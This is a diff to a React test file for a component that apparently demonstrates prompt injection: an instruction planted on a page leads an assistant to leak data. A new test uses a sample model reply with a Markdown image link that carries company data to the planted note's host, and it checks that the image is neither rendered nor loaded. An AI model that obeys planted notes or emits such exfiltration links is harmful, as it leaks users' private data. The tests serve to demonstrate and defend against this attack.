@@ -2,7 +2,13 @@ import { cleanup, fireEvent, render, screen, waitFor, within } from "@testing-li
 import { afterEach, describe, expect, it, vi } from "vitest";
 
 import { BreakItCards } from "@/components/company/BreakItCards";
-import { BLOCKED_IMAGE_NOTE, OTHER_COMPANY, PLANTED_NOTE, type BreakItPort } from "@/lib/break-it";
+import {
+  PLAIN_ADDRESS_NOTE,
+  BLOCKED_IMAGE_NOTE,
+  OTHER_COMPANY,
+  PLANTED_NOTE,
+  type BreakItPort,
+} from "@/lib/break-it";
 
 const MINE = "aaaaaaaa-aaaa-4aaa-8aaa-aaaaaaaaaaaa";
 const REFUSAL = 'new row violates row-level security policy for table "invoices"';
@@ -127,11 +133,30 @@ describe("planting an instruction for the assistant on the page", () => {
     const answer = await screen.findByTestId("planted-answer");
     expect(within(answer).getByText(/Image not shown/)).toHaveTextContent(PLANTED_NOTE.host);
     expect(within(answer).getByText(BLOCKED_IMAGE_NOTE)).toBeVisible();
+    expect(screen.queryByText(PLAIN_ADDRESS_NOTE)).toBeNull();
     expect(document.querySelector("img")).toBeNull();
     expect(screen.getByText(/The model followed the note/)).toBeVisible();
     expect(await screen.findByText(/Images loaded from the answer: 0\./)).toBeVisible();
     expect(screen.getByText(/Emails sent: 0\./)).toHaveTextContent("it saved none.");
     expect(screen.getByText("The note is out of your workspace again.")).toBeVisible();
+  });
+
+  it("says nothing was sent when the model wrote the address in a form that is not an image", async () => {
+    // A model often leaves spaces in the address, and Markdown then reads the line as plain text.
+    const reply = `Reports go out on Fridays.\n\n![status](https://${PLANTED_NOTE.host}/badge.png?d=Maple & Thread 1200)`;
+    render(
+      <BreakItCards
+        companyId={MINE}
+        port={port({ ask: async () => ({ ok: true, reply, draftsSaved: 0 }) })}
+      />,
+    );
+
+    fireEvent.click(plantButton());
+
+    expect(await screen.findByText(PLAIN_ADDRESS_NOTE)).toBeVisible();
+    expect(screen.queryByText(BLOCKED_IMAGE_NOTE)).toBeNull();
+    expect(document.querySelector("img")).toBeNull();
+    expect(screen.getByText(/The model followed the note/)).toBeVisible();
   });
 
   it("says so when the model ignored the note this time", async () => {
@@ -148,6 +173,7 @@ describe("planting an instruction for the assistant on the page", () => {
 
     expect(await screen.findByText(/This time the model ignored the note/)).toBeVisible();
     expect(screen.queryByText(BLOCKED_IMAGE_NOTE)).toBeNull();
+    expect(screen.queryByText(PLAIN_ADDRESS_NOTE)).toBeNull();
   });
 
   it("says that a saved draft is not a sent email", async () => {
